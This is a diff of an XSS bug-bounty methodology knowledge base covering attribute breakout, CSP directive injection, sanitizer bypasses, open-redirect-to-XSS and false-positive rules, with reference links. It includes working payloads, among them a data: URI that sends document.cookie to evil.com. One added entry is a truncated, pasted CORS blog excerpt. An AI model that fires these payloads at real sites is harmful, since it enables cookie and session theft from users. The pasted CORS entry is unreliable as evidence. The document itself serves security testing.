@@ -142,12 +142,6 @@ Derived from xss.fp_rule.template_interpolation_is_escaped_by_the_framework_not_
 
 *Disproof:* Not evidence when the observable cannot be produced at all -- blind, server-side-only, or identical-in-every-case behaviour leaves nothing to show. The originating rule (xss.fp_rule.template_interpolation_is_escaped_by_the_framework_not_by_the_response) states the full boundary.
 
-**A convincing observation for this class is: The captured data is whatever followed the injection point in the response: CSRF tokens, email content, financial data.**
-
-Derived from xss.technique.dangling_markup.exfiltrates_without_script_execution, which states the boundary for this class. The observation above is what a report must contain to be believed: an artifact the reviewer can re-check, not a claim the hunter asserts. A finding without it is an assertion.
-
-*Disproof:* Not evidence when the observable cannot be produced at all -- blind, server-side-only, or identical-in-every-case behaviour leaves nothing to show. The originating rule (xss.technique.dangling_markup.exfiltrates_without_script_execution) states the full boundary.
-
 **An attacker-controlled value reflected inside a quoted HTML attribute can execute script without ever emitting an angle bracket, by terminating the attribute value, adding an onfocus handler plus autofocus, and repairing the trailing markup with a bare x=" so the parser stays in sync.**
 
 Worked case: reflection lands in <div attr="$varUnsafe">. The browser is in the attribute-value (double-quoted) state, so the only character that changes the parsing context is U+0022. The payload " autofocus onfocus=alert(document.domain) x=" closes the quote, adds two attributes, and re-opens a quote so the server's own trailing quote closes it - no '<' or '>' is ever needed. Two independent mechanisms make this fire: autofocus makes the element take focus without user interaction, and onfocus is the handler attribute that receives the code. That pairing is why the payload works with zero interaction against a filter that only strips angle brackets. In practice a hunter should conclude the context from the surrounding markup first, then try the attribute-breakout form before the between-tags form, because a WAF that blocks '<' will look completely clean while this payload still fires. The repair suffix matters too: without x=" the server's remaining markup is parsed as new attributes, which can either abort the tag or produce a different element than the developer intended.
@@ -159,12 +153,6 @@ Worked case: reflection lands in <div attr="$varUnsafe">. The browser is in the 
 Worked case: the response header ends with report-uri /csp-report, and a parameter is reflected into that header value without filtering. Injecting a semicolon terminates report-uri and opens a new directive, so the policy now reads ...; script-src 'nonce-<unknown>' ...; script-src-elem 'unsafe-inline' http://evil.example.com. CSP ignores duplicate directives of the same name rather than merging them, but script-src-elem is a different directive from script-src: it controls script elements specifically, and crucially it is allowed to overwrite an existing script-src. The result is that the carefully generated per-response nonce no longer restricts script elements at all, and a plain <script src=//evil.example.com/x.js> runs. The lesson for a hunter reading a policy header is that a nonce or hash in script-src is not the whole story: enumerate every script-src-* directive present, because the presence of script-src-elem in an attacker-writable header is the difference between a real defence and a decorative one. Note the asymmetry - script-src-elem does not cover event handlers, so inline handlers still need unsafe-inline or a matching nonce.
 
 *Disproof:* The claim is wrong if the site does not reflect any input into the policy, since there is then nothing to inject and the nonce stands. It is also wrong if the reflected value is filtered so a semicolon or a comma cannot appear, because then no new directive can be opened. It is wrong for browsers that do not implement script-src-elem, where an appended script-src would simply be dropped as a duplicate and the original policy would still apply. And it is wrong for servers that deliver the policy as a meta tag rather than a header in a context where the attacker controls only part of the value, since the injected text is then inert element content rather than a directive.
-
-**Client-side template injection in an AngularJS page executes when the framework's expression evaluator parses the attacker's text, so an injected expression that overwrites String.prototype.charAt defeats the sandbox's own identifier check and hands $eval straight to the attacker.**
-
-Worked case: user input reaches an AngularJS template expression. The sandbox is supposed to stop access to window, document and __proto__, but it decides what is an identifier by calling isIdent(ch) on a single character. The payload first assigns 'a'.constructor.prototype.charAt=[].join, so charAt() now returns the whole argument instead of one character. isIdent() then compares its single-character range against a multi-character string, and because the first characters of the longer string fall inside the compared range it returns true for every character - the whole expression is treated as one safe identifier and passes the checks. Only then can $eval('x=alert(1)') be injected, because overwriting charAt takes effect only once sandboxed code has already run. Note that no HTML is involved at all: the payload contains no script element, no event handler, and no angle brackets, so a scanner looking for markup finds nothing. A hunter should look for the framework itself evaluating data - $eval, $interpolate, orderBy, or an expression passed to a filter - and remember that orderBy accepts an expression argument, which gives a code path even where $eval has been removed.
-
-*Disproof:* The claim is wrong on AngularJS 1.6 and later, where the sandbox was removed entirely because it was never a real security boundary, so the charAt overwrite is unnecessary but the payload still works - which does not make the claim false, it makes it outdated as a description of necessity. It is genuinely wrong if the application never passes untrusted data into an AngularJS template expression or filter, because then no evaluation happens at all and the payload is inert text. It is also wrong if a CSP is enforced in a mode that blocks inline script and the expression cannot reach a DOM event AngularJS itself defines, since the CSP path then refuses the execution.
 
 **Injecting an unterminated img src attribute captures the rest of the victim's response into an outbound request URL without executing any script, because the HTML tokenizer stays in the double-quoted attribute value state until it finds the next quotation mark anywhere in the document.**
 
@@ -239,6 +227,30 @@ Derived from xss.test.bypass.parens_free_and_template_literal_probes, which stat
 *Disproof:* Not evidence when the observable cannot be produced at all -- blind, server-side-only, or identical-in-every-case behaviour leaves nothing to show. The originating rule (xss.test.bypass.parens_free_and_template_literal_probes) states the full boundary.
 
 ## Exploitation
+
+**Click-redress at scale is delivered by injecting a framed or scripted payload into HTTP responses in transit, so the framing decision is made by the victim's browser against attacker-chosen bytes.**
+
+Two observable halves. First, the delivery: the payload reaches the victim's browser because something in the response path writes an iframe or script reference into the traffic. CrowdStrike's Linux rootkit analysis describes the mechanism concretely - it inline hooks `tcp_sendmsg` to inject the iframes (or JavaScript code references) into the HTTP traffic, and the C2 response carries the code to be injected. Second, the population: Google's anti-malware team reported identifying web pages that infect vulnerable hosts via drive-by downloads, having investigated billions of URLs and found more than three million unique URLs across over 180,000 sites, so a single confirmed injection mechanism has enormous reach. Hunt: capture the response for a victim page and check whether a foreign-origin `<iframe>` or `<script src>` appears in a body the application did not generate, and whether the page's own X-Frame-Options / frame-ancestors would have blocked framing had the payload not been injected inline. The click-redress completes only if a human clicks; the delivery half alone is the finding.
+
+*Disproof:* If the responses served to the victim contain no attacker-controlled iframe or script reference - verified by diffing the served HTML against the application's own template output across repeated fetches, with no variance - then nothing was injected in transit and this technique is not in play. A 200 whose body hash is stable and contains only same-origin subresources disproves it.
+
+**Specifically, we could expose sensitive data to unintended origins, allow unauthorized actions by malicious websites (CSRF attacks), and even enable attackers to bypass SOP protections through techniques such as cross-site scripting (XSS) .**
+
+other dependencies we pull into the project are secure, without known vulnerabilities. Snyk Open Source , for example, helps check packages for security concerns during development or in continuous integration/continuous delivery (CI/CD) pipelines. CORS security implications and best practices If we don't configure CORS correctly, we risk triggering the security vulnerabilities mentioned earlier. Specifically, we could expose sensitive data to unintended origins, allow unauthorized actions by malicious websites (CSRF attacks), and even enable attackers to bypass SOP protections through techniques such as cross-site scripting (XSS) . To avoid such scenarios, always follow best practices when implementing CORS configurations. You can also take further security steps, like implementing headers outside of CORS, which we'll cover later in this section. Best practices Best practices like restricting allowed origins, using secure cookies and tokens, and limiting exposed headers are essential to keep your applications and users secu
+
+*Disproof:* Refuted when the CORS policy restricts allowed origins to a specific list and sensitive responses and credentialed requests are not exposed to unintended origins. Settle it by requesting with an unlisted Origin and with credentials; if the response lacks the reflected origin and the data is not readable, the claimed exposure does not occur.
+
+**CVE-2020-9496 is unsafe XML-RPC deserialization in Apache OFBiz 17.12.03; an XML-RPC request can deserialize attacker-controlled data, and NVD also records a cross-site scripting issue in the same component.**
+
+OFBiz exposes an XML-RPC endpoint that deserializes request data. NVD records that XML-RPC requests in 17.12.03 are vulnerable to unsafe deserialization and XSS. CWE-502 describes the deserialization primitive: untrusted data is processed without ensuring the resulting object is valid. The test should confirm the OFBiz version and reach the XML-RPC endpoint with a controlled serialized payload; a login page or version string alone does not prove the deserialization path.
+
+*Disproof:* The finding fails when OFBiz is not 17.12.03, the XML-RPC endpoint is disabled or patched, or the request does not reach a deserialization sink.
+
+**** An image pipeline that re-encodes pixels but preserves attacker-controlled EXIF/metadata (comment, XPComment, description) lets stored XSS or info leak via the metadata even though the image pixels themselves are sanitised.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: F3 — EXIF / metadata-stripping bypass (client metadata reaches served file)
+
+*Disproof:* ** If the served file’s metadata contains none of the submitted EXIF strings (stripped to empty / allowlisted values only), there is no EXIF-carried finding for that pipeline.
 
 **XSS can cause a variety of problems for the end user that range in severity from an annoyance to complete account compromise.**
 
@@ -335,12 +347,6 @@ In practice on HTB this shows up as: | `<script>document.body.style.background =
 Write-up provenance: Esther7171/HackTheBox-Writeups-Walkthroughs :: Write-ups/Academy/05. Web Exploitation/27. Cross-Site Scripting (XSS)/Cross-Site Scripting (XSS).md (713 words, classified web).
 
 *Disproof:* Refuted when the payload is returned HTML-encoded with no executable sink, which shows the output is contextually escaped rather than vulnerable.
-
-**Client-side template injection executes when the framework scans rendered content for template expressions and evaluates any it finds.**
-
-The mechanism is that the value is not treated as text but as template source. A framework that scans the page for expressions and executes them will evaluate an attacker-supplied expression during render, launching script without any HTML breakout. Hunt for it by finding which template engine the app uses and locating any user input that reaches its render path — the AngularJS family is the common case. Check whether a framework sandbox is present, but treat it as a speed bump rather than a boundary.
-
-*Disproof:* This is wrong if user input never reaches a template render path, if the framework escapes the value before interpolation, or if the value is inserted as a plain data attribute the engine never evaluates.
 
 **An injected unclosed attribute makes the browser send the rest of the response to an attacker URL, achieving data capture with no script execution.**
 
@@ -466,6 +472,24 @@ For each JSON endpoint record the response Content-Type. If the body holding att
 
 *Disproof:* The endpoint returns application/json and no code path inserts the response body into an HTML document, so injected markup is never parsed as markup.
 
+**Sanitizer output that parses as safe in the sanitizer's DOM becomes executable when re-parsed by the browser on `innerHTML` assignment. Four DOMPurify ≤3.1.2 bypasses disclosed 2024 (nesting-depth flattening CVE-2024-47875, template-regex CVE-2025-26791, triple-parse `<form>/<table>` in Mermaid, second-order DOM clobbering of `__depth`) mean a payload that is inert in sanitizer logs executes as DOM XSS. DIGEST covers generic sanitizer-bypass and DOM clobbering→textContent, but not serialization-mutation/coercion where the *sanitizer itself* creates the payload.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: XSS-1. Mutation XSS (mXSS) via sanitizer/browser parse differential — DOMPurify 2024 bypasses
+
+*Disproof:* ** On a patched DOMPurify ≥3.1.3/3.2.4 build, take the exact 2024 PoC payloads, sanitize, assign via `innerHTML`, and diff sanitizer-expected tree vs browser DOM. If no new event-handler/`javascript:`/`data:` node appears and no callback fires across all four PoCs, mXSS does not reproduce on this version.
+
+**Pages that deploy Trusted Types (`createHTML`) are still DOM-XSS exploitable when the app ships a passthrough/default policy (`createHTML: s=>s`, tag-strip only) or when tainted data reaches non-TT sinks (`location.href/hash`, `window.name`, `document.cookie`, `window.open(javascript:)`) that TT does not gate. DIGEST covers CSP nonce bypass but not TT policy/sink gaps.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: XSS-2. Trusted Types bypass via uncovered sinks / passthrough default policy
+
+*Disproof:* ** Enumerate all `trustedTypes.createPolicy` calls and all TT-gated sinks on the page. If every policy enforces a real sanitizer, no passthrough policy exists, and the tainted source never reaches an uncovered sink (verified by a TT violation firing on a probe payload), the bypass fails.
+
+**Payloads inside `<svg><mtext>` / MathML foreign-content integration points are parsed as text by the sanitizer but re-interpreted as HTML by the browser, yielding executable nodes. Systematic sanitizer testing (19,843 payloads across 11 sanitizers) found payloads inert *before* sanitization that become dangerous *after* ("coercion") — the sanitizer creates the vulnerability, O(1) entry cost. Distinct from DIGEST's stored/reflected execution-context rules.**
+
+2026 web-improve research (A2A/OpenCode cross-checked). Title: XSS-3. SVG/MathML integration-point XSS and sanitizer coercion attacks
+
+*Disproof:* ** Feed MathML/SVG integration-point and coercion PoCs through the target sanitizer, then `innerHTML`-assign and inspect the live DOM. If the browser DOM contains no executable element and the serialized output equals the sanitizer's tree for all PoCs, coercion does not reproduce.
+
 ## Variations
 
 **A sanitizer can be bypassed with mutation XSS: markup that is safe under the sanitizer's parser is re-parsed by the browser into an executable form.**
@@ -510,6 +534,12 @@ Read the policy before grading a finding. A nonce must be securely generated on 
 
 *Disproof:* Freeze sensitive DOM objects (Object.freeze), type-check window properties before use (instanceof), sanitize id/name attributes before insertion, or declare globals with let/const so they are not window-properties.
 
+**When a redirect destination is reflected into a JavaScript navigation sink (window.location, document.location, location.href, $.redirect), attacker-supplied javascript: or data: URIs escape validation and execute arbitrary script in the victim's browser (DOM-based XSS).**
+
+1) Find a redirect parameter whose value is interpolated into JavaScript (e.g. location.href = input or window.location.replace(input)). 2) Send a javascript: URI such as ?url=javascript:alert(document.domain). 3) Send a data: URI to exfiltrate data: ?url=data:text/html,<script>document.location='https://evil.com/steal?c='+document.cookie</script>. 4) The script executes in the origin of the trusted domain, enabling session-token theft and UI redressing. 5) Report this as DOM-based XSS, escalated from the base open redirect, separately from the transport flaw.
+
+*Disproof:* If the application escapes or strips the scheme before reflecting the value into a JavaScript sink, if it validates the target against an allowlist, or if the redirect is performed at the server (HTTP 3xx) rather than in the browser, the javascript: or data: URI never executes.
+
 **SVG onload and mutation XSS (mXSS) are bypass classes that survive html-sanitizer allow-lists: SVG fires onload automatically even where <script> is filtered, and mXSS exploits the parser/serialiser round-trip so a sanitizer sees a benign tree while the browser re-parses it into a dangerous one.**
 
 (1) SVG onload: <svg onload=alert(1)> fires automatically when the SVG node is rendered, and the SVG namespace expands the allowed event-handler set, so if <script> is filtered but SVG is allowed, onload breaks through. (2) mXSS: a sanitizer parses HTML, serializes it (innerHTML), and the browser re-parses; the two parsers disagree, exposing a tag the sanitizer blessed. (3) Classic noscript example: the sanitizer sees a benign title attribute inside <noscript>, but on re-parse the browser treats </noscript> as a real end tag and exposes <img onerror>. (4) DOMPurify pre-3.2.7 (and 2.5.3-2.5.8) carried this exact class - CVE-2025-15599 and CVE-2026-0540 - and the fix is to pin >= 3.2.7 / 2.5.9 and never mutate sanitizer output.
@@ -547,14 +577,6 @@ Not yet researched.
 Not yet researched.
 
 ## Common False Positives
-
-**Reject a report's 'steals session cookies' impact claim when the session cookie carries the HttpOnly attribute, and restate the impact as in-origin action on behalf of the victim instead.**
-
-Why it looks vulnerable: the XSS itself may be completely real and the boilerplate impact section reaches for cookie exfiltration out of habit - 'document.cookie' to the attacker's endpoint, replay the cookie, done. Reporting impact you have not verified is the most common way a genuine finding gets downgraded to 'unvalidated/invalid' by triage.
-The mechanism: HttpOnly tells the browser to keep the cookie out of the document.cookie API. Script running in the page cannot read it, so the exfiltration payload has nothing to send - the chain terminates at the sink. Note the scope of that protection precisely: it protects the cookie's CONFIDENTIALITY, not the ability of the injected script to act. The session cookie is still automatically attached by the browser to every request the injected script makes to the origin, so the attacker keeps full request capability under the victim's session - they can read and write data, change settings, recover stored credentials, or issue privileged same-origin requests. The finding is not dead; only the stated impact is wrong.
-Exactly what observation kills it: look at the Set-Cookie header on the response that establishes the session and check for HttpOnly. Then, inside your own injected script, print document.cookie - if the session cookie name is absent from that output, the theft chain is broken. Restate the report: 'arbitrary JavaScript in the victim's authenticated origin' with the specific same-origin actions available, and note the residual confidentiality path - a session-fixation or password-reset token, or a password-manager autofill value, is still reachable even when the cookie itself is not.
-
-*Disproof:* The rule is wrong if the session cookie lacks HttpOnly and document.cookie returns it to injected script, in which case full session replay IS achievable and the original impact claim stands. It is also wrong when the sensitive credential is not the cookie at all - a JWT or API token in localStorage or sessionStorage, or a CSRF token readable from the DOM, is unaffected by HttpOnly. Read the Session Management cheat sheet's own warning before assuming HttpOnly helps: it only protects the confidentiality of that one cookie.
 
 **Reject a DOM or reflected XSS candidate when the live page ships a CSP whose script-src carries a nonce or hash source without unsafe-inline and without strict-dynamic, because your injected inline script and inline event handlers cannot execute.**
 
@@ -689,6 +711,14 @@ The classic false positive is a reflected parameter that appears un-escaped in a
 - Invalidated by: The page's origin exposes no authenticated state, no same-origin privileged endpoints and no tokens reachable from injected script, leaving only a bare popup.
 - **Rejection rule:** A reflected XSS on an anonymous, read-only page is not automatically informational; it still executes script in every visitor's origin.
 
+**Hypothesis:** User input echoed verbatim into a response served with Content-Type: application/json, text/plain, or application/octet-stream is not reflected XSS unless the browser can be made to parse that response as HTML: XSS requires the payload to reach an HTML or script execution context, not merely to be reflected.
+- Invalidated by: It IS XSS if the same parameter also lands in an HTML response, if the Content-Type is absent or set to a sniffable value so a browser renders it as HTML, or if the API output is later written into the DOM through an unsafe sink (innerHTML, document.write, eval). Test the sink path, not the echo.
+- **Rejection rule:** User input echoed verbatim into a response served with Content-Type: application/json, text/plain, or application/octet-stream is not reflected XSS unless the browser can be made to parse that response as HTML: XSS requires the payload to reach an HTML or script execution context, not merely to be reflected.
+
+**Hypothesis:** A filter that only deletes the literal string "script" from user input is not a control at all: the surrounding angle brackets survive, so the injected tag remains well-formed and still executes.
+- Invalidated by: The rule is false if the filter is a real parser-based sanitiser rather than a substring delete - a tokenising HTML sanitiser that rebuilds the document from a permitted list of elements and attributes neutralises the split-tag payload because the brackets are consumed as part of a rejected tag, not left orphaned. It is also false if a downstream layer re-encodes or re-parses, or if the filter strips all angle brackets rather than a keyword. And the rule is only about the filter: if the value is separately output-escaped at render time, the split payload is inert regardless of what the filter did.
+- **Rejection rule:** A filter that only deletes the literal string "script" from user input is not a control at all: the surrounding angle brackets survive, so the injected tag remains well-formed and still executes.
+
 **Hypothesis:** Reject a sanitizer-bypass XSS claim when the rendered page shows the payload as inert text with the dangerous markup stripped, because a payload that does not become live DOM in the browser is not a bypass.
 - Invalidated by: The rule is wrong if a real element with a live event handler or a navigable javascript:/data: URL is present in the rendered DOM and your callback endpoint receives the request - that is a genuine sanitizer bypass and a real XSS, even if the sanitizer appeared to strip <script>. The rule also does not apply where the string is sanitized and then mutated or re-serialised before insertion, since the protection can be voided downstream; check the sink, not the sanitizer call.
 - **Rejection rule:** Reject a sanitizer-bypass XSS claim when the rendered page shows the payload as inert text with the dangerous markup stripped, because a payload that does not become live DOM in the browser is not a bypass.
@@ -734,12 +764,6 @@ When a DOM XSS attempt fails silently, check whether the source string is percen
 OWASP requires a different encoding per destination: HTML attribute encoding for attributes, \xHH for JavaScript contexts, %HH for URLs, and URL encoding followed by HTML attribute encoding when a URL is placed in an href or src. Output that is encoded for one context and then consumed in another is the mechanism behind most missed XSS, and the encoding looks correct in review while doing nothing at the sink. Confirm the encoding applied matches the context where the value actually lands — for a JSON endpoint that means the Content-Type is application/json rather than text/html.
 
 *Disproof:* This is wrong if the value is context-correctly encoded by a vetted encoder for its exact destination, or if it is inserted as a property value on a sink that encodes automatically.
-
-**An HttpOnly session cookie removes the cookie-exfiltration chain, so impact must be restated as in-origin actions rather than session theft.**
-
-Inspect Set-Cookie for the session identifier and check the HttpOnly attribute. If present, document.cookie cannot read it, so a steal-the-cookie-and-replay proof of concept is impossible. Rescope the finding to what injected script can still do in-origin: read the DOM, call authenticated APIs, capture auto-filled credentials, and report that reduced chain honestly rather than claiming account takeover.
-
-*Disproof:* The session cookie lacks HttpOnly and document.cookie returns it inside the injected script, so full session replay is achievable.
 
 **A payload that fires an alert only in the hunter's own browser demonstrates script execution but not a reportable vulnerability, because impact requires the payload to reach another user's session or a reachable victim path.**
 
@@ -882,6 +906,14 @@ PROCEDURE. (1) Enumerate ENTRY points: every query parameter and body field, the
 
 ## Impact
 
+**Where the template is evaluated decides the ceiling of the finding: a client-side injection buys arbitrary JavaScript in the victim's browser, not code execution on the remote server, so the two must not be reported with the same severity.**
+
+Where the template is evaluated decides the ceiling of the finding: a client-side injection buys arbitrary JavaScript in the victim's browser, not code execution on the remote server, so the two must not be reported with the same severity.
+
+HackTricks reference: Client Side Template Injection (CSTI) (pentesting-web/client-side-template-injection-csti.md)
+
+*Disproof:* A client-side template injection that yields code execution on the remote server, or that produces no JavaScript execution in the victim's browser at all, refutes this impact boundary.
+
 **The same reflected XSS has materially higher impact on a page behind login than on an unauthenticated page, because the victim's session grants privileged in-origin actions.**
 
 Score reflected XSS by what the victim's session can do, not by the payload. On an unauthenticated page the ceiling is whatever an anonymous session may reach. On a page behind login, document the concrete privileged actions the injected script can perform in-origin (read sensitive records, modify data, act as the victim) and note that a compromised privileged user escalates to full application control. Attach the authenticated-path proof, not just the anonymous one.
@@ -924,6 +956,8 @@ Not yet researched.
 
 ## References
 
+- **breachvex.com** (research)
+  - <https://breachvex.com/learn/xss-mutation>
 - **cheatsheetseries.owasp.org** (cheatsheet)
   - <https://cheatsheetseries.owasp.org/cheatsheets/Content_Security_Policy_Cheat_Sheet.html>
   - <https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html>
@@ -935,10 +969,20 @@ Not yet researched.
   - <https://cheatsheetseries.owasp.org/cheatsheets/Prototype_Pollution_Prevention_Cheat_Sheet.html>
   - <https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html>
   - <https://cheatsheetseries.owasp.org/cheatsheets/XSS_Filter_Evasion_Cheat_Sheet.html>
+- **chs.us** (research)
+  - <https://chs.us/guides/xss/>
 - **codereviewlab.com** (practitioner)
   - <https://www.codereviewlab.com/learning/advanced-xss>
+- **crowdstrike.com** (writeup)
+  - <https://www.crowdstrike.com/blog/http-iframe-injecting-linux-rootkit/>
 - **cwe.mitre.org** (taxonomy)
+  - <https://cwe.mitre.org/data/definitions/502.html>
+  - <https://cwe.mitre.org/data/definitions/601.html>
   - <https://cwe.mitre.org/data/definitions/79.html>
+- **cyber-security.wiki** (practitioner)
+  - <https://cyber-security.wiki/docs/application-security/web/Open-Redirect/>
+- **decryptiondigest.com** (research)
+  - <https://decryptiondigest.com/blog/file-upload-vulnerability-testing-remediation>
 - **deepstrike.io** (practitioner)
   - <https://deepstrike.io/blog/nextjs-security-testing-bug-bounty-guide>
 - **developer.mozilla.org** (docs)
@@ -946,6 +990,10 @@ Not yet researched.
   - <https://developer.mozilla.org/en-US/docs/Web/API/Element/innerHTML>
   - <https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API>
   - <https://developer.mozilla.org/en-US/docs/Web/API/Window/postMessage>
+- **github.com** (research)
+  - <https://github.com/Zyrexnn/Cybermes/blob/961a0dd3d2d2f66a07a416ade3b1d4473b64802e/knowledge/hack-skills/skills/xss-cross-site-scripting/ADVANCED_XSS_TRICKS.md>
+  - <https://github.com/dmbs335/the-map/blob/main/05-client-side/mutation-xss.md>
+  - <https://github.com/dmbs335/the-map/blob/main/05-client-side/open-redirect.md>
 - **guides.rubyonrails.org** (writeup)
   - <https://guides.rubyonrails.org/security.html>
 - **html.spec.whatwg.org** (docs)
@@ -963,11 +1011,11 @@ Not yet researched.
   - <https://owasp.org/www-community/attacks/xss/>
 - **portswigger.net** (research)
   - <https://portswigger.net/research/practical-web-cache-poisoning>
+  - <https://portswigger.net/web-security/cors/>
   - <https://portswigger.net/web-security/cross-site-scripting>
   - <https://portswigger.net/web-security/cross-site-scripting/cheat-sheet>
   - <https://portswigger.net/web-security/cross-site-scripting/content-security-policy>
   - <https://portswigger.net/web-security/cross-site-scripting/contexts>
-  - <https://portswigger.net/web-security/cross-site-scripting/contexts/client-side-template-injection>
   - <https://portswigger.net/web-security/cross-site-scripting/dangling-markup>
   - <https://portswigger.net/web-security/cross-site-scripting/dom-based>
   - <https://portswigger.net/web-security/cross-site-scripting/exploiting>
@@ -981,16 +1029,29 @@ Not yet researched.
 - **raw.githubusercontent.com** (writeup)
   - <https://raw.githubusercontent.com/Esther7171/HackTheBox-Writeups-Walkthroughs/main/Write-ups/Academy/05.%20Web%20Exploitation/27.%20Cross-Site%20Scripting%20%28XSS%29/Cross-Site%20Scripting%20%28XSS%29.md>
   - <https://raw.githubusercontent.com/HackTricks-wiki/hacktricks/master/src/pentesting-web/browser-extension-pentesting-methodology/browext-xss-example.md>
+  - <https://raw.githubusercontent.com/HackTricks-wiki/hacktricks/master/src/pentesting-web/client-side-template-injection-csti.md>
   - <https://raw.githubusercontent.com/HackTricks-wiki/hacktricks/master/src/pentesting-web/xss-cross-site-scripting/README.md>
   - <https://raw.githubusercontent.com/HackTricks-wiki/hacktricks/master/src/pentesting-web/xss-cross-site-scripting/abusing-service-workers.md>
   - <https://raw.githubusercontent.com/HackTricks-wiki/hacktricks/master/src/pentesting-web/xss-cross-site-scripting/chrome-cache-to-xss.md>
+- **safeguard.sh** (research)
+  - <https://safeguard.sh/resources/blog/unrestricted-file-upload-vulnerabilities-risks-and-fixes>
+- **secra.es** (practitioner)
+  - <https://secra.es/en/blog/file-upload-vulnerability-webshell-rce>
+- **security.googleblog.com** (research)
+  - <https://security.googleblog.com/2008/02/all-your-iframe-are-point-to-us.html>
+- **services.nvd.nist.gov** (research)
+  - <https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2020-9496>
+- **snyk.io** (writeup)
+  - <https://snyk.io/blog/security-implications-cors-node-js/>
+  - <https://snyk.io/blog/thymeleaf-injection/>
 - **sonarsource.com** (writeup)
   - <https://www.sonarsource.com/blog/mxss-the-vulnerability-hiding-in-your-code/>
 - **swisskyrepo.github.io** (dataset)
   - <https://swisskyrepo.github.io/PayloadsAllTheThings/XSS%20Injection/>
 - **vuejs.org** (writeup)
   - <https://vuejs.org/guide/best-practices/security.html>
-- **vulnsy.com** (practitioner)
+- **vulnsy.com** (docs)
+  - <https://www.vulnsy.com/cheat-sheets/open-redirect>
   - <https://www.vulnsy.com/cheat-sheets/xss>
 - **w3.org** (writeup)
   - <https://www.w3.org/TR/CSP3/>
